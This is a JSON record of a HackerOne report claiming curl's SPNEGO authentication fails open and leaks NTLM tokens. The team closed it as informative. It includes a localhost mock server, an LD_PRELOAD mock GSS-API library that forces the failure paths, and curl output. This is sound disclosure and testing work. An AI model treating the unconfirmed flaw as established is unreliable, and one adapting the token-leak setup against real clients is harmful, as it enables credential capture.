@@ -1,0 +1,115 @@
+{
+  "id": 4351849,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MzUxODQ5",
+  "url": "https://hackerone.com/reports/4351849",
+  "title": "SPNEGO fails open on NTLM restriction errors, leaking NTLM tokens when NTLM is disallowed",
+  "state": "Closed",
+  "substate": "informative",
+  "severity_rating": "medium",
+  "readable_substate": "Informative",
+  "created_at": "2026-12-23T22:11:41.315Z",
+  "submitted_at": "2026-12-23T22:11:41.670Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "srlordelk",
+    "url": "/srlordelk",
+    "profile_picture_urls": {
+      "small": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 35663,
+    "url": "https://hackerone.com/curl",
+    "handle": "curl",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/035/663/2faf4c279d437d64bfda6d23d62ce1833813a4d9_original.png/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "curl",
+      "twitter_handle": "",
+      "website": "https://curl.se",
+      "about": "cURL is an Open Source project providing a library and command-line tool doing internet transfers"
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-12-25T22:08:43.007Z",
+  "bug_reporter_agreed_on_going_public_at": null,
+  "team_member_agreed_on_going_public_at": "2026-12-23T22:41:19.772Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\nIn `lib/vauth/spnego_gssapi.c`, `Curl_auth_decode_spnego_message()` enforces an explicit policy to exclude NTLM (`1.3.6.1.4.1.311.2.2.10`) from SPNEGO (`Negotiate`) authentication, matching SSPI's `\"!ntlm\"` behavior. However, both defensive checks in this function—pre-filtering mechanisms via `Curl_gss_set_neg_mechs()` and post-checking the selected mechanism via `Curl_gss_inquire_context()`—are implemented in a **fail-open** manner.\n\nIf mechanism restriction is unavailable or fails, and `Curl_gss_inquire_context()` fails or does not yet report an underlying mechanism during the initial `GSS_S_CONTINUE_NEEDED` leg, `libcurl` silently proceeds and transmits an NTLMSSP token (`Authorization: Negotiate TlRMTVNTUA...`) to the remote peer.\n\n## Affected Versions\nConfirmed on **curl 8.24.0** (current `master` branch, `lib/vauth/spnego_gssapi.c`).\n\n## Root Cause Analysis\nIn `lib/vauth/spnego_gssapi.c`, `Curl_auth_decode_spnego_message()` attempts to block NTLM in two places, both of which fail open:\n\n### 1. Fail-open pre-filtering (`lib/vauth/spnego_gssapi.c`, lines 178–206)\nWhile `Curl_gss_acquire_cred()` properly fails closed on error (`return CURLE_AUTH_ERROR;`), subsequent errors from `Curl_gss_indicate_mechs()`, `gss_create_empty_oid_set()`, and `Curl_gss_set_neg_mechs()` are only logged via `Curl_gss_log_error()`, and execution falls through to `Curl_gss_init_sec_context()` using the unrestricted `nego->cred`:\n\n```c\n/* Restrict SPNEGO to only use non-NTLM mechanisms */\nmajor_status = Curl_gss_set_neg_mechs(&minor_status, nego->cred,\n                                      filtered_mechs);\nif(GSS_ERROR(major_status)) {\n  Curl_gss_log_error(data, \"gss_set_neg_mechs() failed: \",\n                     major_status, minor_status);\n}\n/* Execution continues without returning CURLE_AUTH_ERROR */\n```\n\nAdditionally, when `HAVE_GSS_SET_NEG_MECHS` is not defined at build time, pre-filtering is skipped entirely, leaving enforcement solely to the post-check below.\n\n### 2. Fail-open post-context check (`lib/vauth/spnego_gssapi.c`, lines 248–267)\nAfter `Curl_gss_init_sec_context()` produces `output_token`, `libcurl` queries the context to verify that NTLM was not negotiated:\n\n```c\ninquire_major = Curl_gss_inquire_context(&inquire_minor,\n                                         nego->context,\n                                         &mech_type);\nif(!GSS_ERROR(inquire_major) && mech_type &&\n   mech_type->length == ntlmssp_oid.length &&\n   !memcmp(mech_type->elements, ntlmssp_oid.elements,\n           ntlmssp_oid.length)) {\n  infof(data, \"SPNEGO chose NTLM, but NTLM is not allowed\");\n  gss_release_buffer(&unused_status, &output_token);\n  Curl_auth_cleanup_spnego(nego);\n  return CURLE_AUTH_ERROR;\n}\n```\n\nIf `Curl_gss_inquire_context()` returns an error (`GSS_ERROR(inquire_major)`), leaves `mech_type` as `GSS_C_NO_OID`, or returns the outer SPNEGO OID (`1.3.6.1.5.5.2`) before context establishment completes (`GSS_S_CONTINUE_NEEDED`), the `if` condition evaluates to false. `libcurl` then assigns `nego->output_token = output_token` and sends the NTLM Type 1 (and subsequent Type 3 NetNTLMv2) message over the network.\n\n## Steps to Reproduce\n*(Note: A minimal mock GSS-API shared library is used below solely to deterministically simulate a GSS-API provider where `gss_set_neg_mechs()` returns `GSS_S_UNAVAILABLE` and `gss_inquire_context()` fails during the initial `GSS_S_CONTINUE_NEEDED` leg.)*\n\n### 1. Start the mock HTTP server (`poc_server.py`)\n```python\nimport base64\nfrom http.server import BaseHTTPRequestHandler, HTTPServer\n\nclass SpnegoTrapHandler(BaseHTTPRequestHandler):\n    def do_GET(self):\n        auth = self.headers.get(\"Authorization\", \"\")\n        if not auth.startswith(\"Negotiate \"):\n            self.send_response(401)\n            self.send_header(\"WWW-Authenticate\", \"Negotiate\")\n            self.send_header(\"Content-Length\", \"0\")\n            self.end_headers()\n            print(\"[*] Sent 401 WWW-Authenticate: Negotiate\")\n            return\n\n        token_b64 = auth.split(\" \", 1)[1].strip()\n        raw = base64.b64decode(token_b64)\n        print(f\"[+] Received Negotiate token ({len(raw)} bytes): {token_b64[:40]}...\")\n\n        if b\"NTLMSSP\\x00\" in raw:\n            print(\"[!] VULNERABLE: NTLMSSP token leaked inside SPNEGO despite NTLM being disabled!\")\n        else:\n            print(\"[-] Token does not contain NTLMSSP signature.\")\n\n        self.send_response(200)\n        self.end_headers()\n        self.wfile.write(b\"OK\")\n\nif __name__ == \"__main__\":\n    print(\"[*] Listening on http://127.0.0.1:8080\")\n    HTTPServer((\"127.0.0.1\", 8080), SpnegoTrapHandler).serve_forever()\n```\n\n```bash\npython3 poc_server.py\n```\n\n### 2. Compile the mock GSS-API provider (`preload_ntlm.c`)\n```c\n#include <gssapi/gssapi.h>\n#include <stdlib.h>\n#include <string.h>\n\nOM_uint32 gss_acquire_cred(OM_uint32 *minor_status, gss_name_t desired_name,\n                           OM_uint32 time_req, gss_OID_set desired_mechs,\n                           gss_cred_usage_t cred_usage, gss_cred_id_t *output_cred_handle,\n                           gss_OID_set *actual_mechs, OM_uint32 *time_rec) {\n    if(minor_status) *minor_status = 0;\n    if(output_cred_handle) *output_cred_handle = (gss_cred_id_t)0x1111;\n    if(actual_mechs) *actual_mechs = GSS_C_NO_OID_SET;\n    if(time_rec) *time_rec = GSS_C_INDEFINITE;\n    return GSS_S_COMPLETE;\n}\n\nOM_uint32 gss_release_cred(OM_uint32 *minor_status, gss_cred_id_t *cred_handle) {\n    if(minor_status) *minor_status = 0;\n    if(cred_handle) *cred_handle = GSS_C_NO_CREDENTIAL;\n    return GSS_S_COMPLETE;\n}\n\nOM_uint32 gss_set_neg_mechs(OM_uint32 *minor_status, gss_cred_id_t cred_handle,\n                            const gss_OID_set mech_set) {\n    if(minor_status) *minor_status = 0;\n    return GSS_S_UNAVAILABLE;\n}\n\nOM_uint32 gss_init_sec_context(OM_uint32 *minor_status, gss_cred_id_t claimant_cred_handle,\n                               gss_ctx_id_t *context_handle, gss_name_t target_name,\n                               gss_OID mech_type, OM_uint32 req_flags, OM_uint32 time_req,\n                               gss_channel_bindings_t input_chan_bindings,\n                               gss_buffer_t input_token, gss_OID *actual_mech_type,\n                               gss_buffer_t output_token, OM_uint32 *ret_flags,\n                               OM_uint32 *time_rec) {\n    static const unsigned char ntlm_type1[] = {\n        'N','T','L','M','S','S','P',0x00,\n        0x01,0x00,0x00,0x00,\n        0x07,0x82,0x08,0xa2,\n        0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,\n        0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00\n    };\n    if(minor_status) *minor_status = 0;\n    if(context_handle) *context_handle = (gss_ctx_id_t)0xdeadbeef;\n    if(output_token) {\n        output_token->length = sizeof(ntlm_type1);\n        output_token->value = malloc(sizeof(ntlm_type1));\n        memcpy(output_token->value, ntlm_type1, sizeof(ntlm_type1));\n    }\n    if(ret_flags) *ret_flags = 0;\n    if(time_rec) *time_rec = GSS_C_INDEFINITE;\n    return GSS_S_CONTINUE_NEEDED;\n}\n\nOM_uint32 gss_inquire_context(OM_uint32 *minor_status, gss_ctx_id_t context_handle,\n                              gss_name_t *src_name, gss_name_t *targ_name,\n                              OM_uint32 *lifetime_rec, gss_OID *mech_type,\n                              OM_uint32 *ctx_flags, int *locally_initiated, int *open) {\n    if(minor_status) *minor_status = 0;\n    if(mech_type) *mech_type = GSS_C_NO_OID;\n    return GSS_S_FAILURE;\n}\n\nOM_uint32 gss_delete_sec_context(OM_uint32 *minor_status, gss_ctx_id_t *context_handle,\n                                 gss_buffer_t output_token) {\n    if(minor_status) *minor_status = 0;\n    if(context_handle) *context_handle = GSS_C_NO_CONTEXT;\n    return GSS_S_COMPLETE;\n}\n\nOM_uint32 gss_release_buffer(OM_uint32 *minor_status, gss_buffer_t buffer) {\n    if(minor_status) *minor_status = 0;\n    if(buffer && buffer->value) {\n        free(buffer->value);\n        buffer->value = NULL;\n        buffer->length = 0;\n    }\n    return GSS_S_COMPLETE;\n}\n```\n\n```bash\ngcc -shared -fPIC preload_ntlm.c -o preload_ntlm.so\n```\n\n### 3. Run `curl --negotiate` (with `--ntlm` disabled)\n```bash\nLD_PRELOAD=./preload_ntlm.so curl -v --negotiate -u : \"http://localhost:8080/\"\n```\n\n### Observed Output\n**curl output:**\n```text\n* Established connection to localhost (127.0.0.1 port 8080) from 127.0.0.1 port 38066 \n* gss_set_neg_mechs() failed: The operation or option is not available or unsupported. Unknown error. \n* Server auth using Negotiate with user ''\n> GET / HTTP/1.1\n> Host: localhost:8080\n> Authorization: Negotiate TlRMTVNTUAABAAAAB4IIogAAAAAAAAAAAAAAAAAAAAA=\n> User-Agent: curl/8.24.0\n> Accept: */*\n> \n< HTTP/1.0 200 OK\n```\n\n**Server output:**\n```text\n[*] Sent 401 WWW-Authenticate: Negotiate\n[+] Received Negotiate token (32 bytes): TlRMTVNTUAABAAAAB4IIogAAAAAAAAAAAAAAAAAA...\n[!] VULNERABLE: NTLMSSP token leaked inside SPNEGO despite NTLM being disabled!\n```\n\n## Impact\n\n## Impact\n\n## Summary:\nIn `lib/vauth/spnego_gssapi.c`, `Curl_auth_decode_spnego_message()` attempts to prevent NTLM (`1.3.6.1.4.1.311.2.2.10`) from being negotiated inside SPNEGO (`--negotiate`) via two checks: pre-filtering mechanisms with `Curl_gss_set_neg_mechs()` and post-checking the context mechanism with `Curl_gss_inquire_context()`. Both checks fail open on error—if `Curl_gss_set_neg_mechs()` is unavailable or fails, and `Curl_gss_inquire_context()` fails or returns no mechanism during the initial `GSS_S_CONTINUE_NEEDED` leg, `libcurl` silently proceeds and transmits an NTLMSSP token (`Authorization: Negotiate TlRMTVNTUA...`) to an untrusted peer despite NTLM being disallowed.",
+  "weakness": {
+    "id": 27,
+    "name": "Improper Authentication - Generic"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 2,
+  "voters": [
+    "pum482930",
+    "sayyestoheaven"
+  ],
+  "severity": {
+    "rating": "medium",
+    "author_type": "User"
+  },
+  "structured_scope": {
+    "databaseId": 18844,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://github.com/curl/curl",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
